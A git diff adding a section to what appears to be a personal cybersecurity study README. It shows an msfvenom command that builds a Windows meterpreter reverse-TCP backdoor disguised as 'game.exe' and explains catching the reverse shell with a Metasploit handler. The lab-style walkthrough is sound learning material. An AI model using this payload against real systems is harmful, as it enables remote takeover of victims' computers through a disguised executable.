@@ -375,3 +375,26 @@ In this image we see that the exploit for `vsftpd 2.3.4` we have to select it by
 
 we can see that we got shell on the target machine .
 
+
+### Msfvenom ###
+
+By using the msfvenom we can generate payload means a backdoor or virus to gain the access to the target computer.
+
+![image](https://github.com/anandurdas11/Exploring_Cyber_security/assets/83402050/6c9e9787-4635-4cc0-a8f5-91ae295a230f)
+
+`sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.219.141 -f exe -o /var/www/game.exe 
+`
+So in this command we try generate `reverse_tcp` payload with `LHOST` it will be  a `.exe ` file 
+that is stored at `/var/www/` and name is `game.exe` 
+
+![image](https://github.com/anandurdas11/Exploring_Cyber_security/assets/83402050/cda082af-7844-402a-b321-5ff9a8f07bf9)
+
+so we have the game file in the target windows computer in kali machine we will listen for the connection using metsaploit.
+
+![image](https://github.com/anandurdas11/Exploring_Cyber_security/assets/83402050/16e3e1c7-ccf9-4777-a793-61ed118d8a1b)
+
+Here we are listening for the incoming connection using the` expliot/multi/handler`  when launch the payload in the target system we will get `meterpreter shell`
+
+![image](https://github.com/anandurdas11/Exploring_Cyber_security/assets/83402050/ef7fdea8-67c3-48c9-85c1-fc22876492ab)
+
+So we can see that we got `reverse shell` access to the target system and we can see the system info by typing `sysinfo` command.
